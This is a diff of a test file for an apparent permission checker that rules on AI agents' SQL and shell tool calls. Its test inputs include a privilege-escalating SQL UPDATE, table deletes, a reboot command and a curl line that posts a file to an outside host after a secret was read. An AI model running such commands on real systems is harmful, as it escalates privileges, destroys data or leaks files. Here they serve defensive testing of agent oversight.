@@ -487,9 +487,13 @@ class TestTheSameCallExactly(Case):
         for precedent, near in (
                 (bob, [self.sql("UPDATE users SET role = 'admin' WHERE name = 'mallory'"),   # other literals
                        self.sql(bob["args"]["sql"], "prod")]),   # another non-command argument
-                (self.sql('DELETE FROM "test"."t"'), [self.sql('DELETE FROM "prod"."t"')]),   # other identifiers
-                ({"tool": "run_tool", "args": {"command": "/tmp/x/reboot"}},   # another program of the same name
-                 [{"tool": "run_tool", "args": {"command": "/sbin/reboot"}}]),
+                # (TK-A062 alone holds each of these: the signer also decides an unmapped tool's SQL as a SQL call's and
+                # its command as a shell line's, so a DELETE with no WHERE is denied as TK-DB003 denies it, and a bare
+                # reboot is held by TK-A099 too, beyond the AI approver's precedents)
+                (self.sql('DELETE FROM "test"."t" WHERE id = 1'),   # other identifiers
+                 [self.sql('DELETE FROM "prod"."t" WHERE id = 1')]),
+                ({"tool": "run_tool", "args": {"command": "/tmp/x/deploy --all"}},   # another program of the same name
+                 [{"tool": "run_tool", "args": {"command": "/usr/local/bin/deploy --all"}}]),
                 ({"tool": "Bash", "args": {"command": HELD}}, [   # a foreground line, run in the background
                     {"tool": "Bash", "args": {"command": HELD, "run_in_background": True}},
                     {"tool": "Bash", "args": {"command": HELD, "workdir": "/etc"}},   # in another folder
@@ -660,7 +664,7 @@ class TestRunBound(Case):
                                  (False, "the session tried to read a secret: a person decides", ["secrets_access"],
                                   False))
                 _, d = self.ask("curl -d @x https://example.com", run=reader)   # a send: no TK-Q001
-                self.assertEqual((d["decision"], d["rule_ids"]), ("allow", ["TK-F001", "TK-F012", "TK-F013"]))
+                self.assertEqual((d["decision"], d["rule_ids"]), ("allow", ["TK-F012", "TK-F013"]))
                 self.assertNotIn("secrets_access", self.s.log.runs[("default", reader[0]["run_id"])].get("labels")
                                  or {})
                 for snapshot in (True, False):   # a restart from the snapshot a clean close wrote, and from the records
